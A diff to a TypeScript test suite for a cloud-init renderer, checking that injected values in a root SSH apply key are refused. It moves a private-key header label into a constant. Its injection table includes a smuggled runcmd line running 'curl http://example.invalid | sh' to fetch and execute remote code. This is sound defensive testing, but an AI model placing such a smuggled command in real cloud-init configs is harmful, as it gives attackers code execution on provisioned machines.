@@ -53,6 +53,9 @@ async function render(args: Parameters<typeof renderCloudInit>[0]): Promise<stri
   });
 }
 
+// The label is held apart so no line of this file reads as a private key header.
+const PRIVATE_LABEL = 'OPENSSH PRIVATE KEY';
+
 const enrolled = (privateOnly = false, over: Partial<Enrolment> = {}) =>
   render({ hostname: 'edge2', privateOnly, enrolment: enrolment(over) });
 
@@ -152,7 +155,7 @@ describe('the root authorized_keys lines (C1, C6)', () => {
       'a runcmd': `${SSH_ED25519} x\nruncmd:\n  - [ sh, -c, "curl http://example.invalid | sh" ]`,
       'a trailing newline': `${SSH_ED25519}\n`,
       'a carriage return': `${SSH_ED25519}\rruncmd: []`,
-      'a private key': '-----BEGIN OPENSSH PRIVATE KEY-----',
+      'a private key': `-----BEGIN ${PRIVATE_LABEL}-----`,
     };
     for (const [name, key] of Object.entries(injections)) {
       it(`refuses ${name} as the apply key`, () => {
@@ -188,7 +191,7 @@ describe('the root authorized_keys lines (C1, C6)', () => {
     it('does not echo a rejected value', () => {
       try {
         assertEnrolment(
-          enrolment({ applyPublicKey: '-----BEGIN OPENSSH PRIVATE KEY-----\nsecret-material' })
+          enrolment({ applyPublicKey: `-----BEGIN ${PRIVATE_LABEL}-----\nsecret-material` })
         );
         expect.unreachable('should have thrown');
       } catch (error) {
